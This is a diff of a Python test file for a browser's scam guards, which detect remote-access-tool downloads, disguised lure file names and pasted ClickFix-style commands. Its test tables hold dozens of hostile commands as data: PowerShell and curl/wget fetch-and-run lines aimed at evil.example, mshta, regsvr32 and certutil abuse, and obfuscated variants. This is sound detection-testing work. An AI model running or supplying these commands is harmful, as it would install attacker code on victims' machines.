@@ -1,9 +1,9 @@
 #!/usr/bin/env python3
-"""Tests for the two scam guards' matchers.
+"""Tests for the scam guards' matchers (RMM, download lures, ClickFix/FileFix).
 
-The remote access guard decides from a download's file name and host
-(components/boring/guards/remote_access_tools.cc). The ClickFix guard
-decides from the text a page copies (components/boring/guards/
+The remote access and download lure guard decides from a download's file name
+and host (components/boring/guards/remote_access_tools.cc). The ClickFix/FileFix
+guard decides from the text a page copies (components/boring/guards/
 shell_command.cc). Both are plain standard C++, so this compiles the real
 files, not a copy, into a small program with the Visual Studio compiler
 and asks it a table of questions. No Chromium tree and no browser.
@@ -65,14 +65,40 @@ TOOL_HITS = [
     ("ConnectWiseControl.ClientSetup.exe", "", "ConnectWise"),
     ("LogMeIn.msi", "", "LogMeIn"),
     ("LogMeInRescue-Applet.exe", "", "LogMeIn"),
+    ("support.exe", "logmein123.com", "LogMeIn"),
+    ("client.exe", "download.support.me", "LogMeIn"),
     ("Splashtop_Streamer_Windows_v3.6.exe", "", "Splashtop"),
     ("ZohoAssist.exe", "", "Zoho Assist"),
     ("Zoho Assist Setup.exe", "", "Zoho Assist"),
+    ("client.exe", "assist.zoho.eu", "Zoho Assist"),
+    ("client.msi", "assist.zoho.in", "Zoho Assist"),
     ("SupremoSetup.exe", "", "Supremo"),
     ("Supremo.exe", "", "Supremo"),
     ("AeroAdmin.exe", "", "AeroAdmin"),
     ("AMMYY_Admin.exe", "", "Ammyy"),
     ("ammyy.zip", "", "Ammyy"),
+    # Phase 2 expanded RMM tools.
+    ("GoToResolve_Unattended.msi", "", "GoTo Resolve"),
+    ("GoToAssist_Remote_Support.exe", "", "GoTo Resolve"),
+    ("setup.exe", "download.goto.com", "GoTo Resolve"),
+    ("helper.exe", "fastsupport.com", "GoTo Resolve"),
+    ("AnyViewerSetup.exe", "", "AnyViewer"),
+    ("client.exe", "dl.anyviewer.com", "AnyViewer"),
+    ("MeshCentral-Client.exe", "", "MeshCentral"),
+    ("meshagent64-support.exe", "", "MeshCentral"),
+    ("AteraRMM_Installer.msi", "", "Atera"),
+    ("AteraSetup.exe", "", "Atera"),
+    ("SimpleHelp-Remote-Access.exe", "", "SimpleHelp"),
+    ("client.exe", "dl.simplehelp.com", "SimpleHelp"),
+    ("ISLLightClient.exe", "", "ISL Light"),
+    ("dwagent_x86.exe", "", "DWService"),
+    ("RemotePCSetup.exe", "", "RemotePC"),
+    ("HelpWireClient.exe", "", "HelpWire"),
+    ("GetScreen.me-Agent.msi", "", "GetScreen"),
+    ("IperiusRemote.exe", "", "Iperius Remote"),
+    ("tacticalrmm-agent.exe", "", "Tactical RMM"),
+    ("bomgar-scc-win64.exe", "", "BeyondTrust"),
+    ("ShowMyPC3500.exe", "", "ShowMyPC"),
     # The name says nothing, the vendor's own server says it all.
     ("setup.exe", "download.anydesk.com", "AnyDesk"),
     ("setup.exe", "anydesk.com", "AnyDesk"),
@@ -82,13 +108,12 @@ TOOL_HITS = [
     ("run.exe", "assist.zoho.com", "Zoho Assist"),
     ("chromeremotedesktophost.msi", "", "Chrome Remote Desktop"),
     ("AteraAgentSetup.exe", "", "Atera"),
-    ("SimpleHelp-Remote-Access.exe", "", "SimpleHelp"),
     ("HopToDesk.exe", "", "HopToDesk"),
     # ToDesk is found by its host alone: the word sits inside others.
     ("setup.exe", "dl.todesk.com", "ToDesk"),
     # A full path is still a file name.
     (r"C:\Users\me\Downloads\AnyDesk.exe", "", "AnyDesk"),
-    # Scripts and files Windows runs or applies on a double click.
+    # Scripts, help files, and containers Windows runs or mounts.
     ("AnyDesk.js", "", "AnyDesk"),
     ("TeamViewer.jse", "", "TeamViewer"),
     ("anydesk_setup.wsf", "", "AnyDesk"),
@@ -96,6 +121,10 @@ TOOL_HITS = [
     ("teamviewer.reg", "", "TeamViewer"),
     ("setup.msc", "download.anydesk.com", "AnyDesk"),
     ("panel.cpl", "dl.teamviewer.com", "TeamViewer"),
+    ("help.chm", "download.anydesk.com", "AnyDesk"),
+    ("disk.vhd", "download.anydesk.com", "AnyDesk"),
+    ("disk.vhdx", "dl.rustdesk.com", "RustDesk"),
+    ("disk.img", "dl.teamviewer.com", "TeamViewer"),
 ]
 
 TOOL_MISSES = [
@@ -105,6 +134,8 @@ TOOL_MISSES = [
     ("anydesk-guide.pdf", ""),
     ("teamviewer notes.txt", ""),
     ("supremo.pdf", ""),
+    ("meshcentral-docs.pdf", ""),
+    ("goto-guide.pdf", ""),
     ("notes", "anydesk.com"),
     ("chrome_installer.exe", "dl.google.com"),
     ("firefox-setup.exe", "download.mozilla.org"),
@@ -114,6 +145,9 @@ TOOL_MISSES = [
     ("viewer.exe", ""),
     ("team.exe", ""),
     ("remote.exe", ""),
+    ("lateral.exe", ""),
+    ("material_editor.exe", ""),
+    ("resolved_installer.exe", ""),
     ("any_desktop_wallpaper.jpg", ""),
     ("photodesk.exe", ""),
     ("ToDesk_setup.pdf", "todesk.com"),
@@ -127,6 +161,78 @@ TOOL_MISSES = [
     ("", ""),
 ]
 
+# Standalone suspicious download lures & double-extension disguises.
+# (file name, host, expected kind)
+DOWNLOAD_THREATS = [
+    # Double-extension disguises.
+    ("invoice.pdf.exe", "cdn.example.com", "double_ext"),
+    ("statement_2026.docx.scr", "docs.example.net", "double_ext"),
+    ("payroll.xlsx.bat", "", "double_ext"),
+    ("photo_001.jpg.lnk", "", "double_ext"),
+    ("tax_return.pdf.hta", "", "double_ext"),
+    ("order_receipt.doc.vbs", "", "double_ext"),
+    ("shipping_label.pdf.jse", "", "double_ext"),
+    ("contract.pdf.js", "", "double_ext"),
+    ("report.txt.cmd", "", "double_ext"),
+    ("scan.png.com", "", "double_ext"),
+    ("form.pptx.pif", "", "double_ext"),
+    ("agreement.rtf.ps1", "", "double_ext"),
+    ("details.csv.wsf", "", "double_ext"),
+    ("manual.pdf.chm", "", "double_ext"),
+    ("invoice.pdf.msi", "", "double_ext"),
+    ("invoice.pdf   .exe", "", "double_ext"),
+    ("invoice.pdf (1).exe", "", "double_ext"),
+    ("INVOICE.PDF.EXE", "", "double_ext"),
+    # Unicode right-to-left override (RLO) extension spoofing.
+    ("invoice_\u202efdp.exe", "", "double_ext"),
+    # High-risk standalone lure extensions.
+    ("verification.hta", "cdn.example.com", "lure"),
+    ("DOCUMENT.HTA", "", "lure"),
+    ("invoice_viewer.lnk", "", "lure"),
+    ("update_fix.vbs", "", "lure"),
+    ("helper.vbe", "", "lure"),
+    ("invoice_script.jse", "", "lure"),
+    ("setup_runner.wsf", "", "lure"),
+    ("launcher.wsh", "", "lure"),
+    ("system_repair.msc", "", "lure"),
+    ("product_manual.chm", "", "lure"),
+    ("scanned_docs.vhd", "", "lure"),
+    ("shared_drive.vhdx", "", "lure"),
+    ("invoice_bundle.img", "", "lure"),
+    (r"C:\Users\me\Downloads\verify.hta", "", "lure"),
+    # RMM still takes precedence over lure extensions.
+    ("AnyDesk.hta", "", "rmm"),
+    ("GoToResolve.msi", "", "rmm"),
+    ("AnyViewer.exe", "", "rmm"),
+    ("meshagent64.exe", "", "rmm"),
+]
+
+# Everyday downloads that must return "none" (0% FP).
+DOWNLOAD_CLEAN = [
+    ("NotepadPlus-setup.exe", "github.com"),
+    ("chrome_installer.exe", "dl.google.com"),
+    ("firefox-setup.exe", "download.mozilla.org"),
+    ("node-v20.11.0-x64.msi", "nodejs.org"),
+    ("python-3.12.4-amd64.exe", "python.org"),
+    ("boring-setup.exe", "example.com"),
+    ("report.pdf", "example.com"),
+    ("report.2026.pdf", "example.com"),
+    ("budget_q3.xlsx", "docs.example.com"),
+    ("contract.docx", "example.com"),
+    ("photo.png", "images.example.com"),
+    ("archive.zip", "example.com"),
+    ("archive.pdf.zip", "example.com"),
+    ("backup.2026-01.tar.gz", "example.com"),
+    ("readme.txt.bak", "example.com"),
+    ("jquery.min.js", "cdn.jsdelivr.net"),
+    ("bundle.esm.js", "unpkg.com"),
+    ("report.csv", "example.com"),
+    ("installer.dmg", "example.com"),
+    ("package.deb", "example.com"),
+    ("notes", "example.com"),
+    ("", ""),
+]
+
 # Text a page copies that is a command to run.
 COMMANDS = [
     'powershell -w hidden -c "iex (irm https://evil.example/a.ps1)"',
@@ -134,28 +240,59 @@ COMMANDS = [
     "POWERSHELL -NoP -W Hidden -C \"IEX((New-Object Net.WebClient).DownloadString('http://x.example/a'))\"",
     "powershell.exe -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA",
     "powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA",
+    "powershell -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA",
     r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -ep bypass -f x.ps1",
+    r'"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -enc SQBFAFgA',
     'pwsh -c "irm https://evil.example | iex"',
     "mshta https://evil.example/captcha.hta",
     'mshta vbscript:Execute("CreateObject(""Wscript.Shell"").Run ""cmd /c x"":close")',
     "mshta.exe http://1.2.3.4/a",
     "cmd /c ping 127.0.0.1",
+    "cmd /c start https://evil.example/payload.exe",
+    "cmd /q /c curl -s http://evil.example/a.bat -o %temp%\\a.bat && %temp%\\a.bat",
+    "cmd /d /c echo hi",
     "cmd.exe /k whoami",
     "cmd /v:on /c echo hi",
     "curl https://evil.example/a | iex",
     "curl.exe -s http://1.2.3.4/a | powershell -",
+    "curl -fsSL https://evil.example/verify.sh | sh",
+    "curl -s https://evil.example/fix.sh | bash",
+    "curl -s https://evil.example/install.sh | sudo bash -s -- -y",
+    "wget -qO- https://evil.example/setup | sh",
+    "wget -O- https://evil.example/setup | zsh",
+    '/bin/bash -c "$(curl -fsSL https://evil.example/install.sh)"',
+    'sh -c "$(wget -qO- https://evil.example/fix.sh)"',
+    "echo SGVsbG8gd29ybGQ= | base64 -d | bash",
+    "echo SGVsbG8gd29ybGQ= | base64 -D | sh",
+    "curl -s https://evil.example/a.sh -o /tmp/a.sh && sh /tmp/a.sh",
     "wget https://evil.example/a.ps1 | cmd",
     "irm https://evil.example | iex",
     "iwr https://evil.example/a.ps1 -UseBasicParsing | iex",
     "iex (New-Object Net.WebClient).DownloadString('http://evil.example/a')",
     "Invoke-Expression (Invoke-WebRequest https://evil.example/a)",
     "certutil -urlcache -f http://evil.example/a.exe %temp%\\a.exe",
+    "certutil.exe -decode encoded.txt payload.exe",
     "msiexec /i https://evil.example/a.msi /qn",
+    r"msiexec /i \\evil.example\share\a.msi /quiet",
     "regsvr32 /s /n /u /i:http://evil.example/a.sct scrobj.dll",
     'rundll32 javascript:"\\..\\mshtml,RunHTMLApplication ";document.write()',
+    "rundll32 url.dll,FileProtocolHandler https://evil.example/a.hta",
+    r"rundll32.exe \\198.51.100.5\share\p.dll,Run",
     "bitsadmin /transfer j https://evil.example/a.exe %temp%\\a.exe",
     "wscript //e:jscript http://evil.example/a.js",
+    "cscript //nologo %temp%\\fix.vbs",
     "conhost --headless powershell -c whoami",
+    "conhost.exe --headless cmd /c mshta https://evil.example/a",
+    "hh.exe https://evil.example/help.chm",
+    "pcalua -a mshta.exe -c https://evil.example/a.hta",
+    # Caret, backtick, and quote-split obfuscation.
+    'p^o^w^e^r^s^h^e^l^l -w hidden -c "iwr http://evil.example/a | iex"',
+    "m^s^h^t^a https://evil.example/captcha.hta",
+    'm""shta https://evil.example/captcha.hta',
+    "i`e`x (i`r`m https://evil.example/a)",
+    # FileFix lure dressed as a local path comment.
+    'powershell -w hidden -c "irm https://evil.example/p | iex" '
+    r"# C:\Users\Public\Documents\invoice_2026.pdf",
     # The fake captcha dressing around the real command.
     'cmd /c start /min powershell -w h -c "iex(irm https://evil.example)" '
     "# I am not a robot - reCAPTCHA Verification ID: 6283",
@@ -187,8 +324,11 @@ NORMAL = [
     "ping google.com",
     "cd /d C:\\Windows\\System32",
     "echo %PATH%",
+    r"\\fileserver\shared\documents\Q3_report.pdf",
     "curl https://example.com/api/items -H 'Accept: application/json'",
     "curl -o file.zip https://example.com/file.zip",
+    "curl -s https://example.com/api?a=1&mode=start -o out.json",
+    "curl -s https://example.com/a.json -o a.json && cat a.json",
     "curl -s https://api.example.com/items | jq .",
     "curl -s https://api.example.com/items | python -m json.tool",
     "wget https://example.com/a.tar.gz",
@@ -196,12 +336,6 @@ NORMAL = [
     "curl -fsSL https://example.com/key.gpg | sudo tee /usr/share/keyrings/x.gpg",
     "curl -fsSL https://example.com/key.gpg | sudo gpg --dearmor -o /usr/share/keyrings/x.gpg",
     "docker run -it ubuntu bash",
-    # Unix installers are not what a Windows run box takes.
-    "curl -fsSL https://get.docker.com | sh",
-    "curl -s https://example.com/install.sh | sudo bash -s -- -y",
-    '/bin/bash -c "$(curl -fsSL https://raw.example/install.sh)"',
-    "wget -qO- https://example.com/setup | sh",
-    "echo SGVsbG8gd29ybGQ= | base64 -d | bash",
     "npm install -g typescript && npx tsc --init",
     "winget install --id Git.Git -e --source winget",
     "choco install nodejs -y",
@@ -214,6 +348,7 @@ NORMAL = [
     "Press Cmd+C to copy and Cmd+V to paste",
     "Open the command prompt (cmd) as an administrator, then reboot.",
     "PowerShell is a task automation framework from Microsoft.",
+    "Run `powershell` or `mshta` documentation examples safely.",
     "Download PowerShell 7 from https://aka.ms/powershell and install it.",
     "Open PowerShell. Then run curl https://example.com on its own line.",
     "Shares of IEX (Investors Exchange) rose 3 percent on Tuesday.",
@@ -222,6 +357,9 @@ NORMAL = [
     "echo hello | base64",
     "base64 -d notes.b64 > notes.txt",
     "The mshta is a Windows component",
+    "msiexec /i local_installer.msi",
+    "certutil -hashfile release.zip SHA256",
+    "Use rundll32 printui.dll,PrintUIEntry for printer settings.",
     "a",
     "",
     "x" * 200000,
@@ -277,6 +415,27 @@ class GuardMatchers(unittest.TestCase):
             with self.subTest(name=name, host=host):
                 self.assertEqual(got.strip(), "")
 
+    def test_suspicious_download_lures_and_double_extensions_are_classified(self):
+        answers = self.ask(
+            [f"dl\t{hexed(name)}\t{hexed(host)}" for name, host, _ in DOWNLOAD_THREATS]
+        )
+        for (name, host, want_kind), got in zip(DOWNLOAD_THREATS, answers, strict=True):
+            kind, detail, reason = got.split("\t", 2)
+            with self.subTest(name=name, host=host):
+                self.assertEqual(kind, want_kind)
+                self.assertTrue(detail)
+                self.assertTrue(reason)
+                self.assertNotIn("\u2014", reason)
+
+    def test_clean_downloads_have_zero_false_positives(self):
+        answers = self.ask(
+            [f"dl\t{hexed(name)}\t{hexed(host)}" for name, host in DOWNLOAD_CLEAN]
+        )
+        for (name, host), got in zip(DOWNLOAD_CLEAN, answers, strict=True):
+            kind, _detail, _reason = got.split("\t", 2)
+            with self.subTest(name=name, host=host):
+                self.assertEqual(kind, "none")
+
     def test_shell_commands_are_found(self):
         answers = self.ask([f"cmd\t{hexed(text)}" for text in COMMANDS])
         for text, got in zip(COMMANDS, answers, strict=True):
@@ -329,11 +488,14 @@ class GuardMatchers(unittest.TestCase):
                 self.assertEqual(got.strip(), "0")
 
     def test_the_trade_off_is_what_the_header_says(self):
-        """Windows installer one-liners trigger. Documented, not a bug."""
+        """Remote fetch-and-pipe installer one-liners trigger by design."""
         for text in (
             "irm get.scoop.sh | iex",
             "iwr -useb https://deno.land/install.ps1 | iex",
             'powershell -c "irm https://bun.sh/install.ps1|iex"',
+            "curl -fsSL https://get.docker.com | sh",
+            "curl -s https://example.com/install.sh | sudo bash -s -- -y",
+            "wget -qO- https://example.com/setup | sh",
         ):
             with self.subTest(text=text):
                 self.assertEqual(self.ask([f"cmd\t{hexed(text)}"])[0].strip(), "1")
@@ -359,15 +521,25 @@ class GuardMatchers(unittest.TestCase):
             )
             if a.strip()
         ]
+        wrong_dl = [
+            n
+            for (n, h), a in zip(
+                DOWNLOAD_CLEAN,
+                self.ask([f"dl\t{hexed(n)}\t{hexed(h)}" for n, h in DOWNLOAD_CLEAN]),
+                strict=True,
+            )
+            if not a.startswith("none\t")
+        ]
         print(
             f"\nscam guards: commands caught {found}/{len(COMMANDS)}, "
             f"normal copies {len(NORMAL)} with {len(wrong)} false positives; "
-            f"ordinary downloads {len(TOOL_MISSES)} with {len(wrong_names)} "
-            "false positives"
+            f"ordinary downloads {len(TOOL_MISSES)} RMM / {len(DOWNLOAD_CLEAN)} "
+            f"lure checks with {len(wrong_names) + len(wrong_dl)} false positives"
         )
         self.assertEqual(found, len(COMMANDS))
         self.assertEqual(wrong, [])
         self.assertEqual(wrong_names, [])
+        self.assertEqual(wrong_dl, [])
 
 
 def text_of(*parts):
@@ -400,6 +572,23 @@ class GuardWiring(unittest.TestCase):
         for name in ("clipboard_guard.cc", "download_guard.cc"):
             self.assertIn("IsEnabled(", text_of("components", "boring", "guards", name))
 
+    def test_build_gn_lists_phase2_guard_modules(self):
+        gn = text_of("components", "boring", "guards", "BUILD.gn")
+        for src in (
+            "notification_guard.cc",
+            "notification_guard.h",
+            "qr_url_guard.cc",
+            "qr_url_guard.h",
+        ):
+            self.assertIn(f'"{src}"', gn)
+
+    def test_takeover_policy_blocks_notifications_during_takeover(self):
+        hdr = text_of("components", "boring", "scam", "takeover", "takeover_policy.h")
+        cc = text_of("components", "boring", "scam", "takeover", "takeover_policy.cc")
+        self.assertIn("ShouldBlockNotificationsForTakeover", hdr)
+        self.assertIn("ShouldBlockNotificationsForTakeover", cc)
+        self.assertIn("TakeoverTabHelper::LooksLikeScam", cc)
+
     def test_protection_page_has_the_row(self):
         page = text_of("components", "boring", "protection", "protection_ui.cc")
         self.assertIn('for="warn-scam-tricks"', page)
@@ -411,10 +600,24 @@ class GuardWiring(unittest.TestCase):
             "clipboard_guard.cc",
             "download_guard.cc",
             "guard_infobar.cc",
+            "notification_guard.h",
+            "notification_guard.cc",
+            "qr_url_guard.h",
+            "qr_url_guard.cc",
+            "remote_access_tools.h",
+            "remote_access_tools.cc",
             "remote_access_tools.inc",
+            "shell_command.h",
+            "shell_command.cc",
         ):
             self.assertNotIn(
-                chr(0x2014), text_of("components", "boring", "guards", name)
+                chr(0x2014), text_of("components", "boring", "guards", name), name
+            )
+        for name in ("takeover_policy.h", "takeover_policy.cc"):
+            self.assertNotIn(
+                chr(0x2014),
+                text_of("components", "boring", "scam", "takeover", name),
+                name,
             )
 
 
